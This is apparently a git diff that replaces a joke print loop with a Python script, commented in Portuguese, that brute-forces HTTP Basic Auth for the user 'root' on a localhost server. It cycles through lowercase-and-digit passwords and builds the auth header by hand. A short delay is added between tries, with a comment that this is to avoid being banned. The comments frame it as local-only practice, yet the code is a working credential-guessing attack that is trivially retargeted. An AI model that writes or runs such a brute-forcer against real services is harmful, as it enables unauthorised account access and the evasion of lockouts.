@@ -1,5 +1,40 @@
+import requests
+import base64
+import string
+from itertools import product
 import time
 
-while True:
-    print("all your base are belong to us")
-    time.sleep(1)
+# Configurações
+URL = "http://localhost:8080/"  # URL do servidor protegido
+USERNAME = "root"
+CHARSET = string.ascii_lowercase + string.digits
+PASSWORD_LENGTH = 1  # Altere conforme necessário
+
+# Gera o cabeçalho Authorization manualmente
+def gerar_auth_header(username, password):
+    credenciais = f"{username}:{password}"
+    credenciais_bytes = credenciais.encode("utf-8")
+    credenciais_base64 = base64.b64encode(credenciais_bytes).decode("utf-8")
+    return {"Authorization": f"Basic {credenciais_base64}"}
+
+# Brute-force local apenas
+def brute_force():
+    for combo in product(CHARSET, repeat=PASSWORD_LENGTH):
+        guess = ''.join(combo)
+        headers = gerar_auth_header(USERNAME, guess)
+        print(f"[TRYING] {guess}")
+
+        try:
+            response = requests.get(URL, headers=headers)
+            if response.status_code == 200:
+                print(f"[SUCCESS] Password correta encontrada: {guess}")
+                return guess
+        except Exception as e:
+            print(f"[ERROR] Falha na requisição: {e}")
+
+        time.sleep(0.1)  # Evita banimento
+    print("[FAILED] Nenhuma senha encontrada.")
+    return None
+
+if __name__ == "__main__":
+    brute_force()
